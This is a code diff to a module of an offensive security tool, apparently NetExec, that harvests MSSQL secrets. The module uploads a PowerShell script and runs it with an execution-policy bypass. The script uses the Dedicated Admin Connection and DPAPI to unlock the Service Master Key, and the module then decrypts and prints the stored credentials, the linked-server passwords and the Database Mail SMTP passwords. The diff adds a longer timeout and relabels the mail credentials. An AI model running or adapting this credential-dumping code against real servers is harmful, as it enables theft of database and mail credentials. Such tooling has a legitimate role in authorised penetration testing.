@@ -25,6 +25,7 @@ class NXCModule:
         self.remote_tmp_dir = "C:\\Windows\\Temp\\"
         self.tmp_share = self.remote_tmp_dir.split(":")[1]
         self.script_name = f"mssql_syscredentials{datetime.now().strftime('%Y%m%d%H%M%S')}.ps1"
+        self.timeout = 60
 
     def options(self, context, module_options):
         pass
@@ -86,17 +87,25 @@ class NXCModule:
         remote_script_path = f"{self.remote_tmp_dir}{self.script_name}"
         exec_method = MSSQLEXEC(self.connection.conn, self.logger)
 
-        self.logger.display(f"Copy mssql_syscredentials.ps1 to {remote_script_path}")
         exec_method.put_file(script_content.encode(), remote_script_path)
         if not exec_method.file_exists(remote_script_path):
             self.logger.fail(f"Failed to upload script to {remote_script_path} (is 'Ole Automation Procedures' allowed?)")
             return
 
+        # The collection script opens a DAC, DPAPI-unprotects the SMK and walks every
+        # database, which easily exceeds the default --mssql-timeout (5s). As such we set the
+        # default value to 60 sec
+        try:
+            self.connection.conn.socket.settimeout(self.timeout)
+            self.logger.debug(f"Raised socket read timeout to {self.timeout}s for script execution")
+        except Exception as e:
+            self.logger.debug(f"Could not raise socket read timeout: {e}")
+
         # The PowerShell script reaches each instance's Dedicated Admin Connection
         # (DAC) over the loopback (a local DAC, available by default) and returns the
         # Service Key plus every encrypted secret as hex. All symmetric decryption is
         # done here in Python; see _decrypt_secret.
-        self.logger.display(f"Executing {remote_script_path}")
+        self.logger.display(f"Copying and executing {remote_script_path}")
         output = exec_method.execute(f"powershell.exe -ep Bypass -F {remote_script_path}")
         exec_method.execute(f"del {remote_script_path}")
         self.logger.display(f"{remote_script_path} deleted")
@@ -107,6 +116,14 @@ class NXCModule:
 
         def unhex_str(field):
             return "" if field == "-" else bytes.fromhex(field).decode("utf-8", errors="replace")
+
+        # Pre-scan: a MAIL line marks a CRED (by instance + credential name) as a
+        # Database Mail credential and carries its SMTP context, so we can relabel it.
+        mail_ctx = {}  # (instance hex, name hex) -> decoded "server:port (account)"
+        for line in output.splitlines():
+            parts = line.split()
+            if parts and parts[0] == "MAIL" and len(parts) >= 4:
+                mail_ctx[parts[1], parts[2]] = unhex_str(parts[3])
 
         for line in output.splitlines():
             parts = line.split()
@@ -121,7 +138,12 @@ class NXCModule:
                 elif tag == "CRED" and len(parts) >= 5:
                     inst, name, identity, blob = parts[1], parts[2], parts[3], parts[4]
                     password = self._decrypt_secret(keys[inst], bytes.fromhex(blob))
-                    rows.append((unhex_str(inst), unhex_str(name), unhex_str(identity), password))
+                    # A Database Mail SMTP credential is an ordinary server credential;
+                    # if a MAIL line flagged it, label it as such and show the SMTP
+                    # account/server instead of its opaque GUID name.
+                    ctx = mail_ctx.get((inst, name))
+                    label = f"DatabaseMail: {ctx}" if ctx else unhex_str(name)
+                    rows.append((unhex_str(inst), label, unhex_str(identity), password))
                 elif tag == "LINK" and len(parts) >= 5:
                     inst, srv, login, blob = parts[1], parts[2], parts[3], parts[4]
                     password = self._decrypt_secret(keys[inst], bytes.fromhex(blob))
@@ -142,7 +164,6 @@ class NXCModule:
                 self.logger.debug(f"Failed to parse line {line!r}: {e}")
 
         if not rows:
-            self.logger.display("No credentials, Database Mail or linked server passwords found")
             return
 
         headers = ("Instance", "Credential", "User", "Password")
